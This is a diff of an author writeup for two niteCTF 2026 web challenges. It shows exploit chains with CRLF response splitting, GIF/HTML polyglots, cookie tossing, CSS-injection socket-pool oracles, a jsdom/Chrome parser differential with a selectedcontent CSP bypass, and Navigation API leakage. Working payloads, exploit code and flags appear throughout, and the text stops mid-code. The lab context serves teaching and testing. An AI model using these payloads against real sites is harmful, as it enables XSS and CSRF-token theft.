@@ -2,13 +2,15 @@
 title = "niteCTF'26: OLT & OMT author writeup"
 date = 2026-12-16
 draft = false
-summary = "Two web challenges I wrote for niteCTF 2026. OLT chains HTTP response splitting, GIF/HTML polyglots, CSS injection, and a connection-pool oracle to steal a CSRF token. OMT layers a parser differential between jsdom and Chrome, a selectedcontent CSP bypass, cookie tossing, a meta refresh bridge, and a Navigation API traversal to leak an hourly shift code."
+summary = "author writeup for the two client side web challenges I made for niteCTF 2026. OLT abuses chrome's socket pool as an oracle to steal a CSRF token through CSS, OMT goes through a parser differential, a selectedcontent CSP bypass, cookie tossing and the navigation API to steal a code out of the bot's tab history."
 tags = ["web", "xss", "xs-leaks", "ctf"]
 +++
 
-First time writing web challenges. I've authored rev and crypto before, but this was the first time I had to think from the author side on a full client-side chain. Last year I wanted to make a server-side leaks challenge and ran out of time, so this year was something of a revenge arc. I just wanted to present chained challenges where everything builds on what came before.
+First time writing web challenges. I've authored rev and crypto before but never a full client side chain, and from the author side it's a whole different headache coz you have to think of every way out before the players do. Last year I wanted to make a leaks challenge and ran out of time so this year was kind of a revenge arc.
 
-OLT came out in the first wave at the start of the CTF and ended with 68 solves. OMT I made mid-CTF because I was pissed that OLT got so many solves. It went out in the third wave and ended with 31. There was an unintended solve for OMT by the team that finished first. We'll get to that at the end. Agents go brrrrrrrrrrrrrrrrrrrrr. I thought I had checked for unintended solves but brain fog mid-CTF is real. I couldn't test it properly. That said, I am happy most people who solved it did it the intended way.
+OLT came out in the first wave and ended with 68 solves. OMT I made mid CTF because I was pissed that OLT got so many solves, it went out in the third wave and ended with 31. Source for both is up on the [niteCTF 2026 repo](https://github.com/Cryptonite-MIT/nitectf-2026/tree/main/webex) if you want to follow along.
+
+I'm writing this from the author side, so more of how the chain came together and why things are the way they are. Three players wrote really good writeups from the solver side which I've linked at the end, and they did a few things differently from me which I'll point out as I go.
 
 ---
 
@@ -20,87 +22,33 @@ OLT came out in the first wave at the start of the CTF and ended with 68 solves.
 
 > *It's the support team's last night shift, and the break-glass credential is still in the staff vault. You're just a customer... for now.*
 
-Tessera is a helpdesk. Customers open tickets, attach screenshots, and optionally escalate a ticket URL to Trust & Safety, where an admin reviews it.
+### the idea
 
-A good writeup on this one: [gokongggggggg.github.io/Portfolio/writeups/nitectf-olt](https://gokongggggggg.github.io/Portfolio/writeups/nitectf-olt.html). The timing and calibration details there are worth reading alongside this.
+The whole challenge comes from one browser quirk. Chrome only keeps 6 connections open per host, and usually you only ever notice that when something is being slow. But if you can make the victim's page hold some of those sockets, you can measure how many are left from a completely different origin. That's an oracle and I really wanted to build a challenge around it.
 
-### reading the source
+So I worked backwards from there. I needed an endpoint that holds a request open for as long as you ask it to, which became `/api/live/poll?timeout=`. I needed a way to make the admin's page fire those requests only when something is true, so CSS injection. I needed somewhere to run JS that's same site with the app but not same origin, so an attachment host. And then I had to shut every other leak, which is why the helpdesk has `default-src 'self'`, COOP, CORP and `no-store` on everything. Frames, popups, cache probing, outbound requests, all dead. The socket pool is the only thing left.
 
-The bot logs in as admin, navigates to the escalated URL, and sits there for 75 seconds. It allows popups but closes any new tab after 3 seconds.
+What came out of that is Tessera, a helpdesk where customers open tickets with screenshots and can escalate a ticket link to an admin for review.
 
-```js
-const REVIEW_MS = 75_000;
-const POPUP_MS  = 3_000;
+### what you need
 
-browser.on('targetcreated', async target => {
-  if (target.type() !== 'page') return;
-  await sleep(POPUP_MS);
-  const p = await target.page().catch(() => null);
-  if (p) await p.close().catch(() => {});
-});
-
-await page.goto(url, { waitUntil: 'load', timeout: 10_000 }).catch(() => {});
-await sleep(REVIEW_MS);
-```
-
-The escalation endpoint only accepts links to `helpdesk.tessera.test` or `files.tessera.test`.
-
-The flag lives at `/staff/vault`, readable by agents and above. Agents are created via `/staff/members`, which requires the admin's CSRF token.
+Flag is at `/staff/vault` and admins and agents can read it. Only an admin can make you an agent:
 
 ```js
 app.post('/staff/members', requireRole('admin'), async (req, res) => {
-  // promotes username to role (agent or customer)
+  const target = String(req.body.username || '');
+  const role = String(req.body.role || '');
+  if (!['agent', 'customer'].includes(role) || target === 'admin' || !await getUser(target)) { /* ... */ }
   await redis.hSet(`user:${target}`, 'role', role);
-  res.redirect('/');
-});
-
-app.get('/staff/vault', requireRole('admin', 'agent'), (req, res) => {
-  res.type('text/plain').send(`Tessera break-glass credential\n\n${FLAG}\n`);
-});
 ```
 
-So the goal is: get the admin's CSRF token, POST to `/staff/members` to promote our account to agent, then GET `/staff/vault`.
+Every POST checks `_csrf` against a token that's made once per session and never changes. So you need the admin's CSRF token, you need the admin's browser to POST it for you, and then you read the vault as yourself.
 
-The theme API lives on `/api/v1` which uses `cors()` with no restrictions, authenticated by a Bearer API token from the settings page.
+The bot logs in as admin, opens whatever you escalate and stays for 75 seconds. Popups are allowed but it kills every popup 3 seconds after it opens. Escalation only takes links to `helpdesk.tessera.test` or `files.tessera.test`.
 
-```js
-const api = express.Router();
-api.use(cors());
-api.use(async (req, res, next) => {
-  const m = /^Bearer (tsk_[a-f0-9]{40})$/.exec(req.get('authorization') || '');
-  // ...
-});
-api.put('/theme', async (req, res) => {
-  const theme = cleanTheme(req.body);
-  await redis.hSet(`user:${req.apiUser}`, 'theme', JSON.stringify(theme));
-  res.json({ ok: true, theme });
-});
-app.use('/api/v1', api);
-```
+### getting script on the files host
 
-And the CSRF token is a 32-hex string stored in the session, rendered into every page as `<meta name="csrf-token" content="...">`.
-
-```js
-app.get('/api/live/poll', async (req, res) => {
-  const timeout = Math.min(Math.max(parseInt(req.query.timeout, 10) || 0, 0), 30000);
-  // holds the connection until timeout or an event fires
-  const event = await new Promise(resolve => {
-    const done = ev => { clearTimeout(timer); live.off(channel, done); resolve(ev); };
-    const timer = setTimeout(() => done(null), timeout);
-    live.on(channel, done);
-    req.on('close', () => done(null));
-  });
-  res.json({ event });
-});
-```
-
-That long-poll endpoint is what makes the XS-Leak tick.
-
----
-
-### script on the attachment host
-
-The attachment upload checks the magic bytes (PNG, JPEG, GIF, WebP) and stores the file under a random 32-hex ID. Files are served by a separate `files.tessera.test` vhost.
+Attachments go through a magic byte check and get stored as `/srv/files/<32 hex>`, nginx serves them on a separate vhost:
 
 ```nginx
 location ~ "^/(?<fid>[a-f0-9]{32})/(?<fname>[^/]+)$" {
@@ -111,41 +59,42 @@ location ~ "^/(?<fid>[a-f0-9]{32})/(?<fname>[^/]+)$" {
 }
 ```
 
-nginx regex captures hold the **decoded** URI. So `%0d%0a` in the filename becomes a literal CRLF in the header value. Requesting `/<fid>/a%0d%0a%0d%0a.html` splits the response like this:
+Only `$fid` decides which file you get, the filename in the URL can be anything you want and nginx picks the content type off its extension. So `/<fid>/x.html` already comes back as `text/html`, the sandbox just kills it.
 
+The bug is that nginx regex captures hold the decoded URI and `add_header` writes it out as is. Ask for `/<fid>/a%0d%0a%0d%0a.html` and the headers end right inside `Content-Disposition`, the CSP and `nosniff` fall into the body where they don't do anything. The file still has to pass the magic byte check so it's `GIF89a<script>...</script>` (switch used a PNG header, same thing). One thing that'll get you is that `Content-Length` is still the stored file size and the headers that fell into the body eat into that, so pad the end of your file or the script gets cut off. Also the app's own attachment links double encode the filename so you have to build the split URL yourself and escalate that.
+
+gokong found a cleaner place for this which I didn't see coming. Port 8081 only has the files vhost on it, so `http://helpdesk.tessera.test:8081/<fid>/...` gets served by the files server but under the helpdesk hostname, and since cookies don't care about ports you can set cookies straight for the helpdesk from there.
+
+### okay but what can that script actually do
+
+Not much on its own. You're on a different origin, the session cookie is httpOnly, the vault sends `default-src 'none'; frame-ancestors 'none'` and everything on the helpdesk has COOP and CORP. You can send credentialed requests to the helpdesk since it's same site and the cookie is Lax, but you can't read a single response back.
+
+What you can do is talk to the API. `/api/v1` has wide open CORS with Bearer auth, and your own token is sitting on the settings page:
+
+```js
+api.put('/theme', async (req, res) => {
+  const theme = cleanTheme(req.body);
+  if (!theme) return res.status(400).json({ error: 'invalid colour value' });
+  await redis.hSet(`user:${req.apiUser}`, 'theme', JSON.stringify(theme));
 ```
-Content-Disposition: inline; filename="a
 
-.html"
-Content-Security-Policy: ...    <-- now body text, not a header
-X-Content-Type-Options: nosniff <-- also body text
-```
+That only sets *your* theme though, the admin can't have a theme at all.
 
-The empty line ends the HTTP header block. CSP and `nosniff` fall into the body, and the browser has no policy to enforce. The `.html` extension makes nginx serve it as `text/html`.
+### putting your stylesheet on the admin's page
 
-The upload check only looks at the first few bytes, so a GIF/HTML polyglot passes: `GIF89a<script>...</script>`. `Content-Length` is still the stored file size, so the headers pushed into the body eat into it. The payload needs trailing padding to avoid truncation.
+Every page loads `/theme.css` and it renders the theme of whoever the session cookie belongs to on that particular request. The page and the stylesheet are two separate requests and nothing says they need to carry the same session.
 
-The escalation feature only accepts links to `helpdesk.tessera.test` or `files.tessera.test`. The split URL is built by hand: `http://files.tessera.test/<fid>/a%0d%0a%0d%0a.html`.
-
-<img src="/assets/media/nitectf26/olt-09-xss-execution.jpg" alt="XSS executing on files.tessera.test with no CSP" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
-
----
-
-### cookie tossing onto the stylesheet only
-
-`files.tessera.test` and `helpdesk.tessera.test` share the parent domain `tessera.test`, so script on the files host can set a cookie scoped to the whole domain:
+From the files host you can set a cookie for all of `tessera.test`, just scoped to that one path:
 
 ```js
 document.cookie = `tessera_sid=${OUR_SID}; domain=tessera.test; path=/theme.css`;
 ```
 
-Browsers send cookies with longer paths first, and express-session takes the first value it sees. For requests to `/theme.css` specifically, the server sees our session and renders our theme. Every other path, including `/desk` and `/api`, still gets the admin cookie. Planting on `/` would make the whole page ours and leave nothing worth stealing — the CSRF token is session-specific so it has to be the admin's session that generates the meta tag we're trying to read.
+Now for `/theme.css` the browser sends both cookies with the longer path first and express-session just takes the first one, so the stylesheet is yours. Every other request, including the page that has the CSRF token in it, still goes as the admin. If you toss it on `/` instead the whole page becomes yours and there's nothing on it to steal lol.
 
----
+### CSS without a closing brace
 
-### CSS injection via the theme API
-
-The settings page exposes six color fields. The API (`PUT /api/v1/theme`) is Bearer-authenticated and open to any origin. Values go into `/theme.css` with no escaping beyond blocking `}`, `<`, and `\`:
+The six colour fields go straight into this:
 
 ```css
 .topbar { background-color: ${primary} }
@@ -156,59 +105,51 @@ The settings page exposes six color fields. The API (`PUT /api/v1/theme`) is Bea
 h1, h2 { color: ${heading} }
 ```
 
-<img src="/assets/media/nitectf26/olt-10-settings-theme.jpg" alt="Settings page showing six color fields and an API token" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
-
-Without `}` you can't close the current rule. CSS nesting helps: open a nested rule, let the template's own `}` close it.
+`cleanTheme` blocks `}`, `<` and `\` so no `\7d` either. You can't close `.topbar` but you don't really need to, you open a nested rule and the template's own `}` closes it for you:
 
 ```
-primary = #1f3b57;html:has([content^='ab']) &{background-image:url(/api/live/poll?timeout=700)
+#7a8896;html:has([content^="ab"]) &{background-image:url(/api/live/poll?timeout=900)
 ```
 
-This becomes:
+The token is in `<meta name="csrf-token" content="...">` on every page and also in the hidden `_csrf` input of the logout form inside `.topbar`, switch went for that one with `&:has(input[name="_csrf"][value^=...])`.
 
-```css
-.topbar { background-color: #1f3b57;html:has([content^='ab']) &{background-image:url(/api/live/poll?timeout=700) }
-```
+Now here's the trap if you want more than one condition per page load. The `}` you borrowed was `.topbar`'s, so everything after your first payload is now nested inside `.topbar`. On the next line `&` means `.topbar .topbar a, ...` which matches nothing, and your second payload just never fires. Nothing tells you this, the only way you see it is by looking at the parsed stylesheet in devtools. The way out is a selector that doesn't care what `&` is, `X:not(&)` matches every `X` that isn't the parent, so if you use a different element per field you get six rules that fire on their own:
 
-The `}` closes the nested rule, not `.topbar`. Everything after it in the file is now nested inside `.topbar`, which means a second field's `&` refers to `.topbar a, .topbar .linkish` inside `.topbar` and silently matches nothing. That's the trap.
-
-The way out: `X:not(&)` matches every `X` that isn't the parent selector's element. Using a distinct element for each field gives six rules that fire independently:
-
-| field | selector used |
+| field | target |
 |---|---|
-| primary | `&` (`.topbar` itself) |
+| primary | `&` |
 | onPrimary | `body:not(&)` |
 | accent | `.foot:not(&)` |
 | surface | `.panel:not(&)` |
 | border | `main:not(&)` |
 | heading | `h1:not(&)` |
 
-<img src="/assets/media/nitectf26/olt-12b-css-injection-zoom.png" alt="theme.css showing injected CSS oracle rules" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
+If you only ever ask one question per load you never run into this at all, which is how both gokong and switch went through without noticing it.
 
----
+### reading it back
 
-### connection-pool counting oracle
+Every rule that matches makes the admin's page fetch a long poll, and each long poll sits on one socket for `timeout` ms. The script on the files host opens the helpdesk in a popup, which is the admin's page with your stylesheet on top, waits for it to load and then checks how many sockets are left.
 
-Chrome allows at most 6 connections per pool group. A conditional `url(/api/live/poll?timeout=700)` holds one socket for 700 ms. If N conditions are true, N sockets are taken.
+My exploit puts six conditions on the page and fires six probes of its own. However many conditions matched, that many probes get stuck in the queue, so you just count the slow ones:
 
-From the XSS page on `files.tessera.test`:
+```js
+async function query(conds) {
+  await setTheme(conds);
+  window.open(H + '/?r=' + rnd(), '_blank', 'noopener');
+  await sleep(SETTLE);
+  const t0 = performance.now();
+  const times = await Promise.all(Array.from({ length: 6 }, () => probe(t0)));
+  return times.filter(t => t > P * 1.5).length;
+}
+```
 
-1. PUT the theme with up to six threshold conditions via the API (Bearer auth, CORS allows it).
-2. `window.open('http://helpdesk.tessera.test/')`. The popup loads as admin with our CSS applied.
-3. After 350 ms, fire six credentialed probes: `fetch('/api/live/poll?timeout=200', {mode:'no-cors', credentials:'include'})`.
-4. Count the probes that took over 300 ms. That count equals the number of true conditions.
+The six conditions are thresholds on the next byte, "below b1", "below b2" and so on, so the count tells you which of 7 buckets the byte falls in. 256 goes to 37 to 6 to 1, three loads a byte and 48 for the whole token, which takes around 50 of the 75 seconds.
 
-Before the main loop, calibrate with two anchors: a known-false condition (`content^=" "` can never match a hex string) and a known-true baseline (`meta[name="csrf-token"]` exists on every page). Measure the median response time for each. Set the detection threshold between the two, so network jitter does not flip the result.
+Stuff that took me the longest to get right while building it: the probes have to be credentialed or they land in a different pool and never queue behind the popup at all. You want to calibrate first with one load where nothing is true and one with three conditions you know are true, so you know what stuck looks like on that box before you trust anything. Every load needs a fresh URL inside `url()` otherwise chrome serves it from cache and never touches a socket. And you have to let each popup drain before the next one, a long poll from the last round still sitting on a socket reads as a match in the next.
 
-The popup is closed by the bot after 3 seconds. One load takes roughly 1 second. The target is the CSRF token in `<meta name="csrf-token" content="<32 hex>">`. Setting six threshold conditions on the next byte gives 7 possible intervals. Three page loads go from 256 to 37 to 6 to 1, so 48 total loads for a full 32-character hex token. The bot has a 75-second window and each load takes roughly 1 second.
+The players did it differently and honestly it worked just as well. switch held five sockets themselves and fired one probe with a 200 ms abort so it's just one bit per load. gokong stacked a bunch of `url()`s on one rule and kept reusing the same popup by changing its `location` inside that 3 second window. Both did plain bit by bit search, 128 loads, and fit it in by sending the next theme PUT while the current load was still being measured.
 
-One-bit binary search would need 128 loads. That's why the multi-condition-per-load design is in there.
-
----
-
-### promotion and flag
-
-With the CSRF token leaked:
+### promotion
 
 ```js
 fetch('http://helpdesk.tessera.test/staff/members', {
@@ -217,19 +158,7 @@ fetch('http://helpdesk.tessera.test/staff/members', {
 });
 ```
 
-The request is same-site, so the admin's `SameSite=Lax` cookie is attached. Our account is promoted. Then:
-
-```
-GET /staff/vault
-
-nite{0n3_l45t_n1t3_w1th_th3_g4ng}
-```
-
-<img src="/assets/media/nitectf26/olt-flag-vault.jpg" alt="Staff vault showing the OLT flag" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
-
-<div style="aspect-ratio:680/760;max-width:680px;margin:1.5em auto">
-<object data="/assets/media/nitectf26/olt-chain.svg" type="image/svg+xml" style="width:100%;height:100%;display:block"></object>
-</div>
+It's same site so the admin's cookie goes along, you're an agent now and `/staff/vault` gives you the flag.
 
 ---
 
@@ -239,256 +168,166 @@ nite{0n3_l45t_n1t3_w1th_th3_g4ng}
 **Flag:** `nite{w41t_l3t5_d0_1t_0n3_m0r3_t1m3}`  
 **Solves:** 31
 
-> *Added mid-CTF in the third wave, after too many OLT solves. First time I've made a challenge that relies on a customizable-select browser bug I'd read about and thought "someone should build a CTF challenge around that."*
+> *One More Time*
 
-Palimpsest is an archival note-taking app. Notes are written in HTML, validated against an allowlist, and stored exactly as submitted. Finished notes can be sent to an archivist at the archive desk, who reviews them from an isolated `render.palimpsest.test` subdomain.
+### the idea
 
-A good writeup on this one: [k0w4lzk1.vercel.app/blog/nitectf26](https://k0w4lzk1.vercel.app/blog/nitectf26). The approach breakdown there is cleaner than anything I could write from the solver side, so I'll keep this to the author perspective.
+There were two chrome things I'd been sitting on for a while and both come from customizable select. Chrome 135+ stopped throwing away tags inside `<select>`, older parsers including jsdom still do, so anything that validates HTML with jsdom and then lets chrome render it now disagrees with chrome about what's inside a select. The other one was a strict-dynamic bypass through `<selectedcontent>`, [crbug 585891788](https://issues.chromium.org/issues/585891788), which got fixed upstream with [WPT PR 65557](https://github.com/web-platform-tests/wpt/pull/65557).
 
-### reading the source
+The first one gets HTML past a validator and the second one turns that HTML into script under a nonce CSP. But that's just an XSS and that's way too short for a third wave challenge, so I built the app such that wherever your XSS lands first is useless, and getting to the place that actually matters takes a few hops through stuff the browser does on its own. The bot pins Chrome for Testing `160.0.8166.0` which is from before the fix.
 
-The bot pins a specific Chrome for Testing build. When an author does that it is worth paying attention to.
+Palimpsest is a notes app. Notes are raw HTML checked against an allowlist and you can send a note to the archive desk where an archivist reviews it in a preview frame.
 
-```dockerfile
-ARG CHROME_VERSION=160.0.8166.0
-```
-
-The bot runs `--js-flags=--jitless,--noexpose_wasm` and `--host-resolver-rules=MAP * ~NOTFOUND, EXCLUDE palimpsest.test, EXCLUDE render.palimpsest.test`. No internet — anything we leak has to come back through the app itself. No popups either; popup blocking is left on (unlike OLT where it was disabled). The bot logs in as archivist, visits `GET /desk/<sid>`, and waits 10 seconds.
-
-The app runs on two hostnames from one container:
-
-```yaml
-networks:
-  default:
-    aliases: [palimpsest.test, render.palimpsest.test]
-```
-
-That shared container means same-site cookies cross the two origins.
-
-The flag is at `/api/desk/escrow`. To call it you need three things simultaneously:
+### what you need
 
 ```js
 app.get('/api/desk/escrow', asyncRoute(async (req, res) => {
   if (!req.user || req.user.role !== 'archivist') return res.status(404).json({ error: 'not_found' });
   if (!tokensMatch(req.get('x-csrf-token'), req.session.csrf)) return res.status(403).json({ error: 'invalid_csrf' });
   if (!tokensMatch(req.get('x-desk-shift'), req.session.shift)) return res.status(403).json({ error: 'shift_required' });
-  res.json({ key: ESCROW_KEY });
+  res.json({ key: ESCROW_KEY, holder: req.user.name });
 }));
 ```
 
-The archivist's session cookie (only the bot has it), their CSRF token as a header, and their shift code as a header. Headers mean this can only come from JS running on the same origin as the API — `palimpsest.test`.
+Archivist session, their CSRF token in a header and a shift code in another header. Custom headers means it has to be a `fetch` from script running on `palimpsest.test`, nothing else gets you there.
 
-The shift code is generated once per hour and given to the archivist at login as a redirect target:
-
-```js
-async function currentShift() {
-  const fresh = `${crypto.randomBytes(16).toString('hex')}:${Date.now()}`;
-  await redis.set('desk:shift', fresh, { NX: true, EX: 3600 });
-  const [code] = (await redis.get('desk:shift') || fresh).split(':');
-  return { code };
-}
-
-// on archivist login:
-res.redirect(`/desk?shift=${shift.code}`);
-```
-
-It never appears in any page body. That redirect URL is the only place it surfaces — entry 1 in the archivist's tab history.
-
-The comment system is the exfil channel. The archivist can post comments on any submitted note and we can read comments on our own notes via `/api/notes/<id>/comments`.
-
-The note validator (`markup.js`) parses submitted HTML with jsdom, walks the resulting DOM, and rejects any element not on the allowlist. It never rewrites the HTML — it either accepts or rejects, and stores exactly what was submitted.
+The shift code is the fun one. It's generated once an hour and the only place it ever shows up is the redirect after login:
 
 ```js
-const ELEMENTS = {
-  p: [], br: [], hr: [], span: [], div: [],
-  h1: [], h2: [], h3: [], h4: [],
-  b: [], i: [], u: [], s: [], em: [], strong: [], small: [], sub: [], sup: [], mark: [], code: [], kbd: [], abbr: [],
-  pre: [], blockquote: ['cite'],
-  ul: [], ol: ['start', 'reversed'], li: ['value'],
-  dl: [], dt: [], dd: [],
-  a: ['href'],
-  table: [], caption: [], thead: [], tbody: [], tfoot: [], tr: [], td: ['colspan', 'rowspan'], th: ['colspan', 'rowspan', 'scope'],
-  details: ['open'], summary: [],
-  figure: [], figcaption: [],
-  label: [], input: ['type', 'checked', 'disabled'],
-  select: ['name', 'disabled', 'multiple'], option: ['value', 'selected', 'disabled', 'label'], optgroup: ['label', 'disabled'],
-};
+res.redirect(next === '/notes' ? `/desk?shift=${shift.code}` : next);
 ```
 
-`script`, `style`, `meta`, `template`, `button`, `selectedcontent` — all absent. `select`, `option`, `optgroup` — present.
+It's never written into any page, it only exists in the archivist's tab history and that was the whole point of it.
 
-The CSP on every response:
+The bot logs in, opens `/desk/<sid>` and sits there for 10 seconds. It can't resolve anything except the two app hostnames and popup blocking is on, so whatever you leak has to come back through the app itself. The archivist can comment on any note and you can read the comments on your own notes, so that's your way out.
+
+### getting past the validator
+
+`markup.js` parses the note with `JSDOM.fragment`, walks every element and rejects anything that's not on the allowlist. It doesn't rewrite anything so what gets stored is exactly what you sent. `select`, `option` and `optgroup` are allowed, `script`, `style`, `meta`, `button` and `selectedcontent` aren't.
+
+In jsdom's "in select" mode a start tag like `<style>` just gets dropped so the tokenizer never switches to raw text. Chrome keeps it, and whatever's inside `<style>` is raw text till `</style>`. Put a quote in the right spot and both parsers end up reading two different documents:
+
+```html
+<select><style><option title="</style><script>X</script>">
+```
+
+jsdom sees one `<option>` with a long title and lets it through, chrome sees a style block and then an actual `<script>`. Only catch is your payload can't have a `"` in it. `<xmp>` does the exact same thing and that's what most players went with.
+
+### getting past the nonce
 
 ```
 script-src 'nonce-RANDOM' 'strict-dynamic'
 ```
 
-Fresh random nonce per response, plus `strict-dynamic`. No inline scripts, no `unsafe-eval`.
+New nonce every response, no inline handlers, `base-uri 'none'`. A script that came out of the parser needs the nonce and one that was created by script doesn't.
 
-Where note HTML ends up matters:
+The print view and the preview also stream the page with the new declarative partial updates (`<?start name=...>` placeholders that get filled later by `<template for=...>`). It looks like exactly the place a CSP bug would be hiding and k0w4lzk1 spent a good while in there, but the bug isn't in it.
 
-| path | how the body is rendered |
-|---|---|
-| `render.palimpsest.test/v/<token>` | written straight into the response (streamed through the HTML parser) |
-| `/notes/<id>/print` | written straight into the response |
-| `/notes/<id>` (owner view) | `innerHTML = body` via JS |
+The pinned version is the hint here. In that build `ScriptLoader::PrepareScript` clears the parser inserted flag at the top and only puts it back further down. If the script isn't connected to the document at that point it bails early with the flag still cleared and the script not marked as started, so if it gets connected again later chrome prepares it a second time and now it looks like something script inserted, which `strict-dynamic` happily lets through.
 
----
-
-### parser differential
-
-jsdom (parse5) uses the HTML5 "in select" insertion mode and silently drops any start tag that isn't `option`, `optgroup`, `hr`, `select`, `input`, `keygen`, `textarea`, `script`, or `template`. Chrome 135+ keeps those elements because of the customizable select feature and processes them normally.
-
-```
-<select><style><option title="</style><script>X</script>">
-```
-
-| parser | result |
-|---|---|
-| parse5 (jsdom) | `select > option[title="</style><script>X</script>"]` (attribute value; no forbidden tags; accepted) |
-| Chrome 160.0.8166.0 | `select > style`, then a real `<script>X</script>` |
-
-<div style="aspect-ratio:680/648;max-width:680px;margin:1.5em auto">
-<object data="/assets/media/nitectf26/omt-parser-diff.svg" type="image/svg+xml" style="width:100%;height:100%;display:block"></object>
-</div>
-
-jsdom sees the script as attribute text and accepts the note. Chrome runs it.
-
-<img src="/assets/media/nitectf26/omt-05-xss-payload-editor.jpg" alt="Note editor showing the XSS payload accepted by the validator" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
-
----
-
-### getting past the nonce
-
-The helpdesk streams note content through the main document parser on the `/print` and submission-preview paths. Scripts inserted that way are parser-inserted and need a matching nonce.
-
-<img src="/assets/media/nitectf26/omt-07-print-view.jpg" alt="Print view of the note, CSP blocking the injected script" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
-
-The bot runs Chrome for Testing 160.0.8166.0, V8 jitless. Searching the Chromium history from that build forward for `selectedcontent` and CSP turns up [crbug 585891788](https://issues.chromium.org/issues/585891788), fixed in 160.0.8176.0. How it works:
-
-While the parser builds the selected option, the `<selectedcontent>` live update detaches the script it is currently working on. A stray `</b>` runs the adoption agency algorithm, which re-inserts the script without its parser-inserted flag. `'strict-dynamic'` sees an uninserted script and trusts it.
-
-Wrapping the bypass around the parser differential:
+And the parser can do both of those for you:
 
 ```html
-<select><button><selectedcontent><b><option selected><div>
-<style><option title="</style>
+<select><button><selectedcontent>
+  <b><option selected><div><script>JS</script></b></div></option>
+</selectedcontent></button></select>
+```
+
+`<selectedcontent>` mirrors whatever option is selected, and rebuilding that mirror while the parser is still inside the option leaves the subtree with your script detached. `</script>` hits the early return, then `</b>` shows up in the wrong order, the adoption agency algorithm moves the `<div>` back somewhere connected and the script runs.
+
+Put that together with the differential and you get what the official solver stores:
+
+```html
+<select><button><selectedcontent><b><option selected><div><style><option title="</style>
 <script>JS</script>
 </b></div></option></selectedcontent></button></select>EXTRA">
 ```
 
-jsdom drops `<button>`, `<selectedcontent>`, `<b>`, `<div>`, and `<style>` inside `<select>`. It sees `<select><option title="...">` with the rest as an attribute value. The sentinel `<hr data-end>` that the validator appends comes through cleanly, so the note is accepted. Chrome builds the full DOM and the bypass fires.
+jsdom drops everything except the select and the option and reads the rest as one attribute, chrome builds all of it.
 
----
+This only fires where the note actually goes through the parser, so `/notes/<id>/print` and the preview at `render.palimpsest.test/v/<token>`. The owner view does `target.innerHTML = data.body` and scripts never run from that.
 
-### escaping the preview frame
+### out of the preview frame
 
-The archivist's desk frames `render.palimpsest.test/v/<token>`, which runs with no session. The app refuses to be framed anywhere else.
+The desk frames `render.palimpsest.test/v/<token>` with `sandbox="allow-scripts allow-same-origin"`. So your script runs there but it's the wrong origin, no session, no top navigation, no popups. Two things still work from in there though.
 
-The desk listens for messages from the preview frame:
-
-```js
-addEventListener('message', e => {
-  if (e.origin !== viewer || e.source !== frame.contentWindow) return;
-  const msg = e.data || {};
-  if (msg.type === 'open' && typeof msg.href === 'string') {
-    const url = new URL(msg.href, location.href);
-    if (url.origin === location.origin) {
-      if (NOTE.test(url.pathname)) location.assign(url.pathname);
-    }
-  }
-});
-```
-
-Only paths matching `/notes/<16 hex>` are allowed. That opens the note in the desk window.
-
-`render.palimpsest.test` is same-site with `palimpsest.test`, so a cookie set from the frame with `domain=palimpsest.test` is sent to the app. Setting it on `path=/notes` means it takes priority over the archivist's session on those paths specifically (longer path wins), while `/desk` and `/api` still use the archivist's cookie.
+First is cookies. `render.palimpsest.test` and `palimpsest.test` are different origins but the same site, so the frame can set a cookie for the parent domain. Same trick as OLT just a different path:
 
 ```js
-document.cookie = `psid=${ATTACKER_SID}; domain=palimpsest.test; path=/notes`;
-parent.postMessage({type: 'open', href: '/notes/<A>'}, '*');
+document.cookie = `psid=${OUR_SID}; domain=palimpsest.test; path=/notes`;
 ```
 
-The desk opens note A under our session.
+Under `/notes` the app sees you now, `/desk` and `/api` still see the archivist.
 
----
+Second is one message. `review.js` lets the preview ask the desk to open a note:
 
-### navigating without running scripts
+```js
+const NOTE = /^\/notes\/[a-f0-9]{16}$/;
+// ...
+} else if (msg.type === 'open' && typeof msg.href === 'string') {
+  const url = new URL(msg.href, location.href);
+  if (url.origin === location.origin) {
+    if (NOTE.test(url.pathname)) location.assign(url.pathname);
+```
 
-Note A's owner view renders the body with `innerHTML`. Scripts never fire that way. But `<meta http-equiv=refresh>` is processed when inserted into the document and CSP has no directive for it.
+So the frame posts `{type:'open', href:'/notes/<A>'}` and the archivist's whole tab goes to your note on the main origin. Notes are owner only, but because of the cookie the owner is you.
 
-Hidden inside the same differential wrapper:
+### innerHTML to the real parser
+
+Note A's page puts the body in with `innerHTML` so no script there, and the regex won't let you ask for `/print` directly. But a `<meta http-equiv=refresh>` still works when it comes in through `innerHTML`, and CSP has nothing for it:
 
 ```html
-...<meta http-equiv=refresh content='0;url=/notes/<B>/print'>">
+<meta http-equiv=refresh content='0;url=/notes/<B>/print'>
 ```
 
-The archivist's window navigates to B's print view, still under the planted cookie. B is streamed through the main parser on the app origin and the bypass fires again.
+The tab moves to B's print view, still under `/notes` so it's still your session, and this time the body is streamed through the parser on `palimpsest.test`. The bypass fires again and now you're finally running on the origin that matters. k0w4lzk1 did it with a single note that refreshes to its own `/print`, which works too and is the version drawn below.
 
----
+### the shift code
 
-### leaking the shift code via Navigation API
+CSRF token is easy now, `fetch('/desk')` goes with the archivist's cookie and the token's right there in the page.
 
-The CSRF token is easy: `/desk` is outside `/notes`, so fetching it returns the archivist's real page with their token in `<meta name="csrf-token">`.
+The shift code is the `?shift=` from the login redirect, a couple of entries back in this same tab. `navigation.entries()` lists them, but the app sends `Referrer-Policy: no-referrer` on everything and under that the entries come back with `url` as `null`:
 
-The shift code only appeared in the redirect URL at login — `GET /desk?shift=<code>`. That page is entry 1 in the tab's history.
-
-`navigation.entries()` lists those entries, but `NavigationHistoryEntry.url` is null for any entry whose document had a `no-referrer` referrer policy. The app sends that everywhere.
-
-The URL is still reachable through a traversal:
+But if you actually go to one of them, the `navigate` event tells you where you're headed and `destination.url` doesn't get nulled:
 
 ```js
 navigation.addEventListener('navigate', e => {
-  if (e.navigationType === 'traverse') {
-    const url = e.destination.url; // full URL, not nulled like entries()
-    fetch('/api/desk/escrow', {
